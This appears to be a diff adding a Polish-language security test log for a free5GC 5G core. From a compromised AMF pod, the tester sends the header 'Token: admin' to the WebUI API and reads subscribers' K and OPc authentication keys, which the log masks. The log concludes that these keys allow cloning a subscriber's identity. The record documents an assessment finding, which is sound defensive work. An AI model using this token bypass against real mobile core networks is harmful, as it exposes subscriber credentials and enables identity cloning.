@@ -1,0 +1,21 @@
+
+==== X3 — WebUI: 'Token: admin' z przejętego poda (2026-11-30T17:44:27+01:00) ====
+Źródło: free5gc-amf-cfcb7f55-fz9hb (nf=amf)  ->  http://webui-service.free5gc.svc:5000
+
+--- 1) GET /api/subscriber BEZ tokenu ---
+HTTP 400
+
+--- 2) GET /api/subscriber z nagłówkiem 'Token: admin' ---
+HTTP 200
+Abonentów: 2
+  imsi****(20 zn.)  PLMN 00101
+  imsi****(20 zn.)  PLMN 00101
+
+--- 3) GET /api/subscriber/<ueId>/<plmn> — dane uwierzytelniające (MASKOWANE) ---
+HTTP 200  ueId=imsi****(20 zn.)
+  K   (permanentKeyValue) = 465B****(32 zn.)
+  OPc (opcValue)          = E8ED****(32 zn.)
+
+==== X3 — PODSUMOWANIE ====
+WERDYKT: POSSIBLE — z przejętej CNF odczytano klucze K/OPc abonentów przez WebUI bez logowania
+  (K+OPc wystarczą do sklonowania tożsamości abonenta w sieci). Zapis (PUT/DELETE) też możliwy — nie testujemy.
